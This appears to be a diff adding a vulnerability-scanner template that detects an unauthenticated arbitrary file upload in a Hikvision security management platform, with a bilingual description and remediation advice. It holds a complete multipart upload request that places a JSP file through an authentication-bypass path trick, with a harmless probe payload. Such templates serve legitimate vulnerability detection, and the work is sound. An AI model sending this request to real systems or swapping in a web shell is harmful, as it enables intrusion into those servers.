@@ -1,0 +1,95 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0272
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: /clusterMgr/clusters/ssl/file;.js
+    Headers: 'Content-Type: multipart/form-data; boundary=--------------------------984514492333278399715408'
+    PostData: |-
+      ----------------------------984514492333278399715408
+      Content-Disposition: form-data; name="file"; filename="languages/default.jsp"
+      Content-Type: image/png
+
+      <%=123%>
+      ----------------------------984514492333278399715408
+      Content-Disposition: form-data; name="proxyAddress"
+
+      8.8.8.8
+      ----------------------------984514492333278399715408--
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: -1
+    Target: ""
+    Condition: contains_any
+    Content: |-
+      200
+      201
+      202
+      204
+      302
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: languages/default.jsp
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 45
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "8.8"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - hikvision
+Tags:
+  - rce
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 海康威视综合安防管理平台clusters接口存在任意文件上传漏洞
+    Description: |-
+      海康威视综合安防管理平台 `/clusterMgr/clusters/ssl/file` 存在远程命令执行漏洞，未经身份验证的远程攻击者可通过该漏洞在服务器端任意执行代码。
+      上传请求里带的文件名是 `languages/default.jsp`，**且**返回成功状态、响应体回显该文件名 → 判定服务端接受了这次上传（多数上传接口成功时返回文件路径/URL，其中含文件名）。
+      本模版只证明「文件被接受」，**不等于可执行**——要证明 getshell 需要再访问上传后的路径（第二步），而语料里没有给出该路径，故未生成；若目标把请求体原样回显（表单回显页），会误报，请人工复核。
+    Solution: 上传接口必须鉴权，并做白名单后缀 + Content-Type 双重校验；上传文件重命名（不保留用户文件名）、存到 Web 根目录之外；禁用上传目录的脚本解析（如 Nginx `location ^~ /uploads { }` 不转发给 PHP）。
+    AffectedProducts: 指纹：app="HIKVISION-综合安防管理平台"
+  en:
+    Name: Hikvision Integrated Security Management Platform clusters Endpoint Arbitrary File Upload Vulnerability
+    Description: |-
+      The Hikvision Integrated Security Management Platform `/clusterMgr/clusters/ssl/file` has a remote command execution vulnerability; an unauthenticated remote attacker can execute arbitrary code on the server side through this vulnerability.
+      The upload request carries the file name `languages/default.jsp`, **and** the response returns a success status and echoes that file name → the server accepted the upload (most upload endpoints return a file path/URL containing the file name on success).
+      This template only proves that the file was accepted, which **does not mean it is executable** — proving getshell would require visiting the uploaded path afterwards (a second step), which the corpus does not provide, so it was not generated; if the target echoes the request body verbatim (a form echo page), it will cause a false positive, please verify manually.
+    Solution: Upload endpoints must require authentication and enforce dual validation of whitelisted file extensions plus Content-Type; rename uploaded files (do not keep user-supplied file names) and store them outside the web root; disable script parsing in upload directories (e.g., Nginx `location ^~ /uploads { }` does not forward to PHP).
+    AffectedProducts: 'Fingerprint: app="HIKVISION-综合安防管理平台"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
